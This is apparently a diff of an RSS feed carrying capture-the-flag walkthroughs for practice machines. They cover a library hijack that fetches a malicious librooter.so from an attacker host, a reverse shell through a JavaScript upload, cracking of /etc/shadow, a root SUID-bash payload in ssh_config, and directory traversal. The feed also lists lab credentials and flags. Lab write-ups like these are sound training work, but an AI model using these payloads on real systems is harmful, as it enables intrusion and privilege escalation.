+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wget http://10.0.0.1:8000/librooter.so -O /lib/librooter.so
+</span></span><span style="display:flex;"><span>/home/alan/random <span style="color:#ae81ff">1</span>
+</span></span></code></pre></div><p>After several attempts, the hijacked function executed and provided a root shell.</p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/random/28.png"></p>
+<p><img alt="Root verification" loading="lazy" src="/images/hmv/random/29.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>eleanor:ladybug
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:ihevathapowah
+</span></span><span style="display:flex;"><span>root:howiarrivedhere
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Lower7 - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/vulnyx/lower7/</link>
       <pubDate>Tue, 03 Nov 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/vulnyx/lower7/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform&lt;/strong&gt;: &lt;code&gt;VulNyx&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty&lt;/strong&gt;: &lt;code&gt;Low&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS&lt;/strong&gt;: &lt;code&gt;Linux&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.11&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, obtain initial access through FTP and a Node.js file upload, and escalate privileges to root using the shadow group.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;p&gt;I started with RustScan to identify the exposed ports and running services.&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.11 -b &lt;span style=&#34;color:#ae81ff&#34;&gt;500&lt;/span&gt; -- -sC -sV -A -oN nmap/init
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE SERVICE REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;21/tcp   open  ftp     syn-ack vsftpd 2.0.8 or later
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3000/tcp open  http    syn-ack Node.js (Express middleware)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-title: Site doesn&amp;#39;t have a title (text/html; charset=utf-8).
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| http-methods:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  Supported Methods: GET HEAD POST OPTIONS
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only two services were exposed:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the VulNyx Lower7 machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform</strong>: <code>VulNyx</code></li>
+<li><strong>Difficulty</strong>: <code>Low</code></li>
+<li><strong>OS</strong>: <code>Linux</code></li>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.11</code></li>
+</ul>
+<p>The objective was to enumerate the target, obtain initial access through FTP and a Node.js file upload, and escalate privileges to root using the shadow group.</p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<p>I started with RustScan to identify the exposed ports and running services.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.11 -b <span style="color:#ae81ff">500</span> -- -sC -sV -A -oN nmap/init
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE REASON  VERSION
+</span></span><span style="display:flex;"><span>21/tcp   open  ftp     syn-ack vsftpd 2.0.8 or later
+</span></span><span style="display:flex;"><span>3000/tcp open  http    syn-ack Node.js (Express middleware)
+</span></span><span style="display:flex;"><span>|_http-title: Site doesn&#39;t have a title (text/html; charset=utf-8).
+</span></span><span style="display:flex;"><span>| http-methods:
+</span></span><span style="display:flex;"><span>|_  Supported Methods: GET HEAD POST OPTIONS
+</span></span></code></pre></div><p>Only two services were exposed:</p>
+<ul>
+<li><strong>21/tcp:</strong> FTP (vsftpd).</li>
+<li><strong>3000/tcp:</strong> HTTP (Node.js / Express).</li>
+</ul>
+<p>FTP looked interesting, so I decided to investigate it first.</p>
+<hr>
+<h2 id="ftp-enumeration">FTP Enumeration</h2>
+<h3 id="anonymous-ftp-access">Anonymous FTP Access</h3>
+<p>I tried connecting to the FTP service using anonymous authentication.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ftp anonymous@10.10.10.11
+</span></span></code></pre></div><p>The server returned an interesting message containing a username:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>a.clark
+</span></span></code></pre></div><p><img alt="FTP anonymous message" loading="lazy" src="/images/vulnyx/lower7/ftp_message.png"></p>
+<h3 id="discovering-ftp-credentials">Discovering FTP Credentials</h3>
+<p>Since I had discovered a valid username, I investigated whether I could recover its password using a password wordlist.</p>
+<p>The attempt was successful, and I obtained valid FTP credentials for <code>a.clark</code>.</p>
+<p><img alt="Hydra FTP credentials" loading="lazy" src="/images/vulnyx/lower7/hydra_clark.png"></p>
+<p>I successfully authenticated to FTP as <code>a.clark</code>.</p>
+<p><img alt="FTP login as a.clark" loading="lazy" src="/images/vulnyx/lower7/ftp_clark.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h3 id="enumerating-the-web-application">Enumerating the Web Application</h3>
+<p>Next, I checked the website running on port 3000.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>http://10.10.10.11:3000
+</span></span></code></pre></div><p>The website displayed a default page without any particularly useful information.</p>
+<p><img alt="HTTP website" loading="lazy" src="/images/vulnyx/lower7/http.png"></p>
+<h3 id="investigating-file-uploads">Investigating File Uploads</h3>
+<p>Since I already had FTP access as <code>a.clark</code>, I started investigating whether I could upload files that would be accessible through the web application.</p>
+<p>I first tried uploading a simple HTML file.</p>
+<p>However, the web application did not serve the uploaded HTML file as expected.</p>
+<p><img alt="HTML upload attempt" loading="lazy" src="/images/vulnyx/lower7/upload_html.png"></p>
+<p>I then experimented with JavaScript files.</p>
+<p>Interestingly, JavaScript files were accepted and processed by the application, while HTML and PHP files were not.</p>
+<p><img alt="HTML file not accepted" loading="lazy" src="/images/vulnyx/lower7/html_no.png"></p>
+<p>This gave me a new direction.</p>
+<p><img alt="JavaScript work" loading="lazy" src="/images/vulnyx/lower7/js.png"></p>
+<p>By abusing the JavaScript upload functionality, I managed to obtain a reverse shell as <code>a.clark</code>.</p>
+<p><img alt="Reverse shell as a.clark" loading="lazy" src="/images/vulnyx/lower7/rev_shell.png"></p>
+<p>I now had initial access to the machine.</p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="checking-sudo-and-doas-permissions">Checking Sudo and Doas Permissions</h3>
+<p>After obtaining access as <code>a.clark</code>, I started the usual privilege-escalation enumeration.</p>
+<p>First, I checked for sudo and doas permissions.</p>
+<p><img alt="Checking sudo and doas" loading="lazy" src="/images/vulnyx/lower7/sudo_doas_no.png"></p>
+<p>There were no useful permissions.</p>
+<h3 id="checking-other-users">Checking Other Users</h3>
+<p>Next, I checked the local user accounts.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/passwd | grep sh$
+</span></span></code></pre></div><p><img alt="Checking local users" loading="lazy" src="/images/vulnyx/lower7/no_users.png"></p>
+<p>There were no other interesting user accounts besides <code>a.clark</code>.</p>
+<h3 id="discovering-the-shadow-group">Discovering the Shadow Group</h3>
+<p>While checking the current user&rsquo;s group memberships, I noticed something interesting.</p>
+<p><code>a.clark</code> was a member of the <code>shadow</code> group.</p>
+<p><img alt="Shadow group membership" loading="lazy" src="/images/vulnyx/lower7/shadow_group.png"></p>
+<p>This was particularly interesting because members of this group can potentially read <code>/etc/shadow</code>, depending on the file permissions.</p>
+<p>I checked the file and discovered that the password hashes were accessible.</p>
+<p><img alt="Reading /etc/shadow" loading="lazy" src="/images/vulnyx/lower7/etc_shadow.png"></p>
+<h3 id="cracking-the-root-password">Cracking the Root Password</h3>
+<p>Since I could access <code>/etc/shadow</code>, I extracted the root password hash and prepared it for offline password auditing.</p>
+<p>I used John the Ripper with the RockYou wordlist.</p>
+<p>The attempt successfully recovered the root password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>bassman
+</span></span></code></pre></div><p><img alt="Cracking the root password" loading="lazy" src="/images/vulnyx/lower7/root_crack.png"></p>
+<h3 id="obtaining-root-access">Obtaining Root Access</h3>
+<p>With the recovered password, I switched to the root account.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su root
+</span></span></code></pre></div><p>The authentication was successful!</p>
+<p>I now had root access to the machine.</p>
+<p><img alt="Root access" loading="lazy" src="/images/vulnyx/lower7/root.png"></p>
+<hr>
+<h2 id="attack-path-summary">Attack Path Summary</h2>
+<ol>
+<li>Enumerate the target and discover FTP and HTTP services.</li>
+<li>Connect anonymously to FTP and discover the username <code>a.clark</code>.</li>
+<li>Recover the FTP password.</li>
+<li>Authenticate to FTP as <code>a.clark</code>.</li>
+<li>Investigate the Node.js application and its file upload functionality.</li>
+<li>Discover that JavaScript files are accepted.</li>
+<li>Obtain a reverse shell as <code>a.clark</code>.</li>
+<li>Enumerate sudo permissions, groups, and local users.</li>
+<li>Discover that <code>a.clark</code> belongs to the <code>shadow</code> group.</li>
+<li>Read <code>/etc/shadow</code> and recover the root password offline.</li>
+<li>Switch to root using the recovered password.</li>
+</ol>
+<hr>
+<h2 id="key-takeaways">Key Takeaways</h2>
+<ul>
+<li>Anonymous FTP access can disclose useful information, including usernames.</li>
+<li>Always investigate file upload functionality when interacting with web applications.</li>
+<li>Different file extensions may be handled differently by the application.</li>
+<li>Always check user group memberships during Linux privilege-escalation enumeration.</li>
+<li>Membership in the <code>shadow</code> group can expose sensitive password hashes.</li>
+<li>Weak passwords can make offline password recovery possible.</li>
+<li>Always check whether recovered credentials can be used with <code>su</code>.</li>
+</ul>
+<p>This machine was a good example of how information disclosed through FTP can lead to initial access, while an interesting group membership can provide a path to root.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>a.clark: dragon
+</span></span><span style="display:flex;"><span>root:bassman
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:9f903b45d270a2d0b95c68b4f3aac03f
+</span></span><span style="display:flex;"><span>root:97b79229372dea359415afef3e350241
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Banner - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/banner/</link>
       <pubDate>Sat, 29 Aug 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/banner/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform:&lt;/strong&gt; HackMyVM&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; &lt;code&gt;Easy&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS:&lt;/strong&gt; &lt;code&gt;Linux&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target IP:&lt;/strong&gt; &lt;code&gt;10.10.10.4&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify the exposed services, obtain initial access through FTP and SSH, and ultimately escalate privileges to root.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan&#34;&gt;RustScan&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.4 -- -sC -sV -A -oN nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;21/tcp   open  ftp     vsftpd 2.0.8 or later
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp   open  ssh     OpenSSH 8.4p1 Debian 5+deb11u3
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;8080/tcp open  http    Werkzeug httpd 3.1.6 (Python 3.9.2)
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The scan identified three exposed services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Banner machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackMyVM</li>
+<li><strong>Difficulty:</strong> <code>Easy</code></li>
+<li><strong>OS:</strong> <code>Linux</code></li>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target IP:</strong> <code>10.10.10.4</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify the exposed services, obtain initial access through FTP and SSH, and ultimately escalate privileges to root.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan">RustScan</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.4 -- -sC -sV -A -oN nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>21/tcp   open  ftp     vsftpd 2.0.8 or later
+</span></span><span style="display:flex;"><span>22/tcp   open  ssh     OpenSSH 8.4p1 Debian 5+deb11u3
+</span></span><span style="display:flex;"><span>8080/tcp open  http    Werkzeug httpd 3.1.6 (Python 3.9.2)
+</span></span></code></pre></div><p>The scan identified three exposed services:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Port</th>
+					<th>Service</th>
+					<th>Version</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>21</td>
+					<td>FTP</td>
+					<td>vsftpd 2.0.8+</td>
+			</tr>
+			<tr>
+					<td>22</td>
+					<td>SSH</td>
+					<td>OpenSSH 8.4p1</td>
+			</tr>
+			<tr>
+					<td>8080</td>
+					<td>HTTP</td>
+					<td>Werkzeug 3.1.6</td>
+			</tr>
+	</tbody>
+</table>
+<hr>
+<h3 id="http-enumeration">HTTP Enumeration</h3>
+<p>Browsing to the web application on port <strong>8080</strong> displayed a security quiz application.</p>
+<p><img alt="HTTP Homepage" loading="lazy" src="/images/hmv/banner/http.png"></p>
+<p>Inspecting the page source revealed what appeared to be credentials.</p>
+<p><img alt="Source Credentials" loading="lazy" src="/images/hmv/banner/src_creds.png"></p>
+<p>Testing those credentials against the FTP service was successful.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ftp 111@10.10.10.4
+</span></span></code></pre></div><p><img alt="FTP Login" loading="lazy" src="/images/hmv/banner/ftp_111.png"></p>
+<p>After logging in, the FTP server exposed a standard home directory containing <code>.bashrc</code>, <code>.profile</code>, and a file named <code>hint</code>.</p>
+<p><img alt="FTP Home" loading="lazy" src="/images/hmv/banner/ftp_home.png"></p>
+<p>The <code>hint</code> file contained:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Do you know what a banner is?
+</span></span></code></pre></div><p>To determine whether write access was available, I uploaded a test file.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>touch test
+</span></span></code></pre></div><p>The upload succeeded, confirming that the FTP account had write permissions.</p>
+<p><img alt="FTP Upload" loading="lazy" src="/images/hmv/banner/ftp_upload.png"></p>
+<p>The FTP login banner contained the following text:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Clever Owls Make
+</span></span><span style="display:flex;"><span>Elephants : Mice
+</span></span><span style="display:flex;"><span>Amazing Zebras Eat
+</span></span><span style="display:flex;"><span>Snakes Eat Crickets
+</span></span><span style="display:flex;"><span>Wild Elephants Love
+</span></span></code></pre></div><p>Taking the first letter of each word reveals:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>COME
+</span></span><span style="display:flex;"><span>MAZE
+</span></span><span style="display:flex;"><span>SEC
+</span></span><span style="display:flex;"><span>WEL
+</span></span></code></pre></div><p>Reconstructing the words produces the SSH credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>welcome:mazesec
+</span></span></code></pre></div><hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the recovered credentials, SSH access was obtained.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh welcome@10.10.10.4
+</span></span></code></pre></div><p><img alt="SSH Access" loading="lazy" src="/images/hmv/banner/ssh_welcome.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<p>Initial enumeration of the user&rsquo;s home directory did not reveal anything useful, so further system enumeration was performed.</p>
+<p>Two privilege escalation paths were identified.</p>
+<hr>
+<h3 id="method-1---writable-ssh-configuration">Method 1 - Writable SSH Configuration</h3>
+<p>Checking the user&rsquo;s sudo permissions revealed the ability to restart the SSH service as root without supplying a password.</p>
+<p><img alt="Sudo Permissions" loading="lazy" src="/images/hmv/banner/sudo_perm.png"></p>
+<p>Searching for world-writable files owned by root identified an interesting target.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -user root -perm -002 -ls 2&gt;/dev/null
+</span></span></code></pre></div><p><img alt="SSH Config" loading="lazy" src="/images/hmv/banner/found_file.png"></p>
+<p>The file <code>/etc/ssh/ssh_config</code> was writable.</p>
+<p><img alt="Writable ssh_config" loading="lazy" src="/images/hmv/banner/ssh_edit.png"></p>
+<p>Appending the following configuration causes SSH to execute an attacker-controlled script as root.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>AuthorizedKeysCommand /bin/bash /tmp/hello
+</span></span><span style="display:flex;"><span>AuthorizedKeysCommandUser root
+</span></span></code></pre></div><p>The payload creates a SUID Bash binary and installs a root SSH key.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e">#!/usr/bin/env bash
+</span></span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>cp /bin/bash /tmp/rootbash
+</span></span><span style="display:flex;"><span>chown root:root /tmp/rootbash
+</span></span><span style="display:flex;"><span>chmod <span style="color:#ae81ff">4755</span> /tmp/rootbash
+</span></span></code></pre></div><p>Restarting SSH executes the payload.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo /sbin/service sshd restart
+</span></span></code></pre></div><p>After the restart, the SUID binary appeared in <code>/tmp</code>.</p>
+<p><img alt="SUID Bash" loading="lazy" src="/images/hmv/banner/suid_file.png"></p>
+<hr>
+<h3 id="method-2---vulnerable-backup-api">Method 2 - Vulnerable Backup API</h3>
+<p>Continuing manual enumeration revealed an application located in <code>/opt/ctf-game</code>.</p>
+<p><img alt="Found ctf-game" loading="lazy" src="/images/hmv/banner/found_opt.png"></p>
+<p>Reviewing <code>main.py</code> exposed an endpoint named <code>/api/backup</code>.</p>
+<p><img alt="API Source" loading="lazy" src="/images/hmv/banner/src_api_backup.png"></p>
+<p>The backup functionality accepted an arbitrary file path and copied it without validation.</p>
+<p><img alt="Backup Code" loading="lazy" src="/images/hmv/banner/api_backup_code.png"></p>
+<p>Because the application executed as <strong>root</strong>, the endpoint was vulnerable to directory traversal, allowing arbitrary file reads.</p>
+<p><img alt="Traversal" loading="lazy" src="/images/hmv/banner/api_backup_exploit.png"></p>
+<p>For example, the root flag could be retrieved directly.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s <span style="color:#e6db74">&#34;http://10.10.10.4:8080/api/backup?file=../../../../../../../../../../../../../root/root.txt&#34;</span>
+</span></span></code></pre></div><hr>
+<h2 id="root">Root</h2>
+<p>Using either privilege escalation method resulted in root access.</p>
+<p><img alt="Root Shell" loading="lazy" src="/images/hmv/banner/root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>FTP
+</span></span><span style="display:flex;"><span>111:banner
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>SSH
+</span></span><span style="display:flex;"><span>welcome:mazesec
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<h3 id="user">User</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>flag{user-509fe78ad30da7792f576cd3a91a57fc}
+</span></span></code></pre></div><h3 id="root-1">Root</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>flag{root-fc7fb423367bb7fccb411758f06f857a}
+</span></span></code></pre></div><hr>
+<h2 id="attack-path">Attack Path</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>HTTP Enumeration on Port 8080
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>Credentials Discovered in Page Source
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>FTP Access as 111
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>FTP Banner Enumeration
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>Banner Acrostic Reveals SSH Credentials
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>SSH Access as welcome
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>Local Enumeration
+</span></span><span style="display:flex;"><span>        ↓
